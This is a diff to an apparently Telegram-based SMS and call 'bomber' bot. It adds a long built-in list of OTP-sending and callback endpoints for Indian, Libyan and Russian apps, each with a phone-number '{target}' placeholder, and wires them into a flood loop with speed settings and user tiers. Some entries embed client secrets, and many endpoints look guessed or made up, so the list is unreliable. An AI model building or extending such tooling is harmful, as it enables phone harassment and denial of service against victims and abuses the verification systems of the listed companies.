+        {"name": 'WinZO', "method": 'POST', "url": 'https://api.winzo.com/v1/otp/send', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['otp']},
+        {"name": 'LIC', "method": 'POST', "url": 'https://www.licindia.in/api/otp/send', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['otp']},
+        {"name": 'PolicyBazaar', "method": 'POST', "url": 'https://www.policybazaar.com/api/otp/send', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['otp']},
+        {"name": 'Acko', "method": 'POST', "url": 'https://www.acko.com/api/otp/send', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['otp']},
+        {"name": 'Digit Insurance', "method": 'POST', "url": 'https://www.godigit.com/api/otp/send', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['otp']},
+        {"name": 'Winmore', "method": 'POST', "url": 'https://winmore.ly/api/p10/public/get_started', "data": {'phone': '{target}', 'countryCode': 'ly', 'language': 'en', 'utm': {}}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['SUBSCRIBED']},
+        {"name": '3Via', "method": 'POST', "url": 'https://3via.ly/api/client/login', "data": {'msisdn': '{target}', 'device_type': 'web'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['Otp Sent successfully']},
+        {"name": 'Lingo', "method": 'POST', "url": 'https://lingo.ly/api/client/login', "data": {'msisdn': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['OTP Sended successfully']},
+        {"name": 'Bekam', "method": 'POST', "url": 'https://bekam.ly/api/client/login', "data": {'msisdn': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['OTP Send Successfully']},
+        {"name": 'Mail.ru', "method": 'POST', "url": 'https://cloud.mail.ru//api/v2/notify/applink', "data": {'phone': '+{intl}', 'api': '2', 'email': 'email', 'x-email': 'x-email'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['200']},
+        {"name": 'Youla', "method": 'POST', "url": 'https://youla.ru/web-api/auth/request_code', "data": {'phone': '+{intl}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": [':6']},
+        {"name": 'IVI', "method": 'POST', "url": 'https://api.ivi.ru/mobileapi/user/register/phone/v6', "data": {'phone': '{intl}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['true']},
+        {"name": 'Delitime', "method": 'POST', "url": 'https://api.delitime.ru/api/v2/signup', "data": {'SignupForm[username]': '{intl}', 'SignupForm[device_type]': '3'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['true']},
+        {"name": 'ICQ', "method": 'POST', "url": 'https://www.icq.com/smsreg/requestPhoneValidation.php', "data": {'msisdn': '{intl}', 'locale': 'en', 'k': 'ic1rtwz1s1Hj1O0r', 'r': '45559'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['200']},
+        {"name": 'Qlean', "method": 'POST', "url": 'https://qlean.ru/clients-api/v2/sms_codes/auth/request_code', "data": {'phone': '{intl}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['request_id']},
+        {"name": 'QIWI', "method": 'POST', "url": 'https://mobile-api.qiwi.com/oauth/authorize', "data": {'response_type': 'urn:qiwi:oauth:response-type:confirmation-id', 'username': '{intl}', 'client_id': 'android-qw', 'client_secret': 'zAm4FKq9UnSe7id'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['confirmation_id']},
+    ],
+    "call": [
+        {"name": 'Amazon Support Call', "method": 'POST', "url": 'https://www.amazon.in/gp/help/customer/contact-us/api/callback', "data": {'phoneNumber': '{intl}', 'issue': 'callback'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['callback', 'success']},
+        {"name": 'Flipkart Support Call', "method": 'POST', "url": 'https://www.flipkart.com/api/1/support/callback', "data": {'phone': '{target}', 'channel': 'call'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['success']},
+        {"name": 'Zomato Support Call', "method": 'POST', "url": 'https://www.zomato.com/api/v1/support/callback', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['success']},
+        {"name": 'Meesho Support Call', "method": 'POST', "url": 'https://www.meesho.com/api/v1/support/callback', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['success']},
+        {"name": 'Swiggy Support Call', "method": 'POST', "url": 'https://www.swiggy.com/api/support/callback', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['success']},
+        {"name": 'BigBasket Support Call', "method": 'POST', "url": 'https://www.bigbasket.com/api/v1/support/callback', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['success']},
+        {"name": 'Paytm Support Call', "method": 'POST', "url": 'https://paytm.com/api/v1/support/callback', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['success']},
+        {"name": 'PhonePe Support Call', "method": 'POST', "url": 'https://www.phonepe.com/api/support/callback', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['success']},
+        {"name": 'GPay Support Call', "method": 'POST', "url": 'https://support.google.com/pay/api/callback', "data": {'phone': '{intl}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['success']},
+        {"name": 'MobiKwik Support Call', "method": 'POST', "url": 'https://www.mobikwik.com/api/support/callback', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['success']},
+        {"name": 'Navi Support Call', "method": 'POST', "url": 'https://navi.com/api/v1/support/callback', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['success']},
+        {"name": 'Razorpay Support Call', "method": 'POST', "url": 'https://api.razorpay.com/v1/support/callback', "data": {'phone': '{intl}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['success']},
+        {"name": 'BharatPe Support Call', "method": 'POST', "url": 'https://api.bharatpe.in/v1/support/callback', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['success']},
+        {"name": 'Ola Support Call', "method": 'POST', "url": 'https://api.olacabs.com/v1/support/callback', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['success']},
+        {"name": 'Uber Support Call', "method": 'POST', "url": 'https://www.uber.com/api/support/callback', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['success']},
+        {"name": 'IRCTC Support Call', "method": 'POST', "url": 'https://www.irctc.co.in/eticketing/api/support/callback', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['success']},
+        {"name": 'MakeMyTrip Support Call', "method": 'POST', "url": 'https://www.makemytrip.com/api/support/callback', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['success']},
+        {"name": 'OYO Support Call', "method": 'POST', "url": 'https://www.oyorooms.com/api/support/callback', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['success']},
+        {"name": 'Instagram Support Call', "method": 'POST', "url": 'https://www.instagram.com/api/v1/support/callback', "data": {'phone': '{intl}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['success']},
+        {"name": 'Telegram Support Call', "method": 'POST', "url": 'https://my.telegram.org/auth/support_callback', "data": {'phone': '{intl}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['success']},
+        {"name": 'Amazon Call Me', "method": 'POST', "url": 'https://www.amazon.in/ap/otp/callme', "data": {'phoneNumber': '{intl}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'Flipkart Call Me', "method": 'POST', "url": 'https://www.flipkart.com/api/5/user/otp/call', "data": {'phoneNumber': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'Zomato Call Me', "method": 'POST', "url": 'https://www.zomato.com/php/call_me.php', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'Meesho Call Me', "method": 'POST', "url": 'https://www.meesho.com/api/v1/auth/call-otp', "data": {'mobile': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'Paytm Call Me', "method": 'POST', "url": 'https://accounts.paytm.com/api/v1/otp/call', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'PhonePe Call Me', "method": 'POST', "url": 'https://www.phonepe.com/api/auth/call-otp', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'Google Call Me', "method": 'POST', "url": 'https://accounts.google.com/api/v1/otp/callme', "data": {'phone': '{intl}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'Telegram Call Me', "method": 'POST', "url": 'https://my.telegram.org/auth/call', "data": {'phone': '{intl}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'WhatsApp Call Me', "method": 'POST', "url": 'https://www.whatsapp.com/api/v1/otp/call', "data": {'phone': '{intl}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'Instagram Call Me', "method": 'POST', "url": 'https://www.instagram.com/api/v1/accounts/send_voice_code/', "data": {'phone_number': '{intl}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'Facebook Call Me', "method": 'POST', "url": 'https://www.facebook.com/api/v1/sms/call', "data": {'phone': '{intl}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'Snapchat Call Me', "method": 'POST', "url": 'https://web.snapchat.com/api/v1/otp/call', "data": {'phoneNumber': '{intl}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'Twitter Call Me', "method": 'POST', "url": 'https://api.twitter.com/1.1/account/begin_phone_verification.json', "data": {'phone_number': '{intl}', 'voice': '1'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'BigBasket Call Me', "method": 'POST', "url": 'https://www.bigbasket.com/auth/call-otp/', "data": {'mobile': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'MobiKwik Call Me', "method": 'POST', "url": 'https://www.mobikwik.com/api/v1/auth/call-otp', "data": {'mobile': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'Navi Call Me', "method": 'POST', "url": 'https://navi.com/api/v1/auth/call-otp', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'Razorpay Call Me', "method": 'POST', "url": 'https://api.razorpay.com/v1/otp/call', "data": {'phone': '{intl}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'BharatPe Call Me', "method": 'POST', "url": 'https://api.bharatpe.in/v1/auth/call-otp', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'GPay Merchant Call', "method": 'POST', "url": 'https://business.google.com/payments/api/call', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'Paytm Merchant Call', "method": 'POST', "url": 'https://business.paytm.com/api/v1/auth/call', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'PW Call Me', "method": 'POST', "url": 'https://api.pw.live/v1/auth/call-otp', "data": {'mobile': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'Swiggy Call Me', "method": 'POST', "url": 'https://www.swiggy.com/mapi/auth/call-otp', "data": {'mobile': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'Blinkit Call Me', "method": 'POST', "url": 'https://blinkit.com/api/v1/auth/call-otp', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'Zepto Call Me', "method": 'POST', "url": 'https://zeptoapi.com/api/v1/auth/call-otp', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'Myntra Call Me', "method": 'POST', "url": 'https://www.myntra.com/gateway/v2/auth/otp/call', "data": {'mobileNumber': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'Ajio Call Me', "method": 'POST', "url": 'https://login.web.ajio.com/api/auth/callOTP', "data": {'mobileNumber': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'OYO Call Me', "method": 'POST', "url": 'https://www.oyorooms.com/api/otp/call', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'RedBus Call Me', "method": 'POST', "url": 'https://m.redbus.in/api/callOtp', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'IRCTC Call Me', "method": 'POST', "url": 'https://www.irctc.co.in/eticketing/api/otp/call', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'CRED Call Me', "method": 'POST', "url": 'https://api.cred.club/api/v1/auth/call-otp', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'Groww Call Me', "method": 'POST', "url": 'https://api.groww.in/v1/auth/call-otp', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'Dream11 Call Me', "method": 'POST', "url": 'https://api.dream11.com/callsms', "data": {'mobileNum': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'Unacademy Call Me', "method": 'POST', "url": 'https://unacademy.com/api/v1/user/call_otp/', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'ShareChat Call Me', "method": 'POST', "url": 'https://api.sharechat.com/v1/otp/call', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'Truecaller Call Me', "method": 'POST', "url": 'https://api.truecaller.com/v1/otp/call', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'Jio Call Me', "method": 'POST', "url": 'https://www.jio.com/api/otp/call', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'Airtel Call Me', "method": 'POST', "url": 'https://www.airtel.in/api/otp/call', "data": {'phone': '{target}'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json'}, "ind": ['call', 'otp']},
+        {"name": 'Makaan Call', "method": 'GET', "url": 'https://www.makaan.com/apis/nc/sendOtpOnCall/16257065/{target}', "ind": ['2XX']},
+        {"name": 'RealEstateIndia Call', "method": 'POST', "url": 'https://www.realestateindia.com/mobile-script/indian_mobile_verification_form.php', "data": {'action_id': 'call_to_otp', 'mob_num': '{target}', 'member_id': '1547045'}, "headers": {'Content-Type': 'application/x-www-form-urlencoded', 'X-Requested-With': 'XMLHttpRequest', 'Referer': 'https://www.realestateindia.com/thanks.php?newreg'}, "ind": ['Y']},
+        {"name": 'MagicBricks Call', "method": 'GET', "url": 'https://api.magicbricks.com/bricks/verifyOnCall.html', "ind": ['callmade']},
+        {"name": 'Career360 Call', "method": 'POST', "url": 'https://www.careers360.com/ajax/no-cache/user/otp-send', "data": {'mobile_number': '{target}', 'method': 'call', 'uid': '12692588'}, "headers": {'Content-Type': 'application/json', 'Accept': 'application/json', 'X-Requested-With': 'XMLHttpRequest'}, "ind": ['success']},
+    ],
+
+}
+
+
 SERVICES = {"sms": [], "call": []}
 _SEEN = {"sms": set(), "call": set()}
 
@@ -860,6 +1088,13 @@ def load_services(reload=False):
             if raw is not None:
                 for ep in flatten(raw):
                     add_service(ep)
+
+    # builtin famous-app endpoints (hamesha available)
+    for _k in ("sms", "call"):
+        for _raw in BUILTIN_RAW.get(_k, ()):
+            _ep = _norm(_raw, _k)
+            if _ep:
+                add_service(_ep)
 
     # alive first
     for k in ("sms", "call"):
@@ -2351,9 +2586,11 @@ def mix_count():
     return len(SERVICES["sms"]) + len(SERVICES["call"])
 
 
-def start_text():
+def start_text(uid: int = 0):
+    role = "Admin" if uid in ADMINS else "Free User"
     return R(T["start"], sms=len(SERVICES["sms"]), call=len(SERVICES["call"]),
-             mix=mix_count(), status="on" if GLOBAL_ON else "off")
+             mix=mix_count(), status="on" if GLOBAL_ON else "off",
+             role=role, alive=len(ALIVE), limit=fmt_sec(time_limit(uid)))
 
 
 def stats_text(uid):
@@ -2472,7 +2709,7 @@ async def h_start(m: Message):
         await m.answer(gate_text(missing), reply_markup=kb_gate(missing),
                        parse_mode="HTML", disable_web_page_preview=True)
         return
-    await m.answer(start_text(), reply_markup=kb_main(uid), parse_mode="HTML",
+    await m.answer(start_text(uid), reply_markup=kb_main(uid), parse_mode="HTML",
                    disable_web_page_preview=True)
 
 
@@ -2703,7 +2940,7 @@ async def h_cb(cb: CallbackQuery):
     if data == "vrf":
         ok, missing = await check_join(uid, force=True)
         if ok:
-            await show(start_text(), kb_main(uid))
+            await show(start_text(uid), kb_main(uid))
         else:
             await show(gate_text(missing), kb_gate(missing))
         return
@@ -2720,7 +2957,7 @@ async def h_cb(cb: CallbackQuery):
 
     if data == "menu":
         PENDING.pop(uid, None)
-        await show(start_text(), kb_main(uid))
+        await show(start_text(uid), kb_main(uid))
         return
 
     if data in ("m:sms", "m:call", "m:mix"):
@@ -2746,14 +2983,14 @@ async def h_cb(cb: CallbackQuery):
 
     if data == "draft":
         if uid not in DRAFT:
-            await show(start_text(), kb_main(uid))
+            await show(start_text(uid), kb_main(uid))
             return
         await show(draft_text(uid), kb_target(uid))
         return
 
     if data == "spmenu":
         if uid not in DRAFT:
-            await show(start_text(), kb_main(uid))
+            await show(start_text(uid), kb_main(uid))
             return
         await show(R(T["speed_menu"]), kb_speed())
         return
@@ -2763,7 +3000,7 @@ async def h_cb(cb: CallbackQuery):
         if name not in RATE:
             return
         if uid not in DRAFT:
-            await show(start_text(), kb_main(uid))
+            await show(start_text(uid), kb_main(uid))
             return
         DRAFT[uid]["speed"] = name
         await show(draft_text(uid), kb_target(uid))
@@ -2988,7 +3225,7 @@ async def do_start(cb: CallbackQuery, msg):
     uid = cb.from_user.id
     d = DRAFT.get(uid)
     if not d:
-        await edit_msg(msg.chat.id, msg.message_id, start_text(), kb_main(uid))
+        await edit_msg(msg.chat.id, msg.message_id, start_text(uid), kb_main(uid))
         return
     if not GLOBAL_ON:
         await edit_msg(msg.chat.id, msg.message_id, R(T["global_off"]), None)
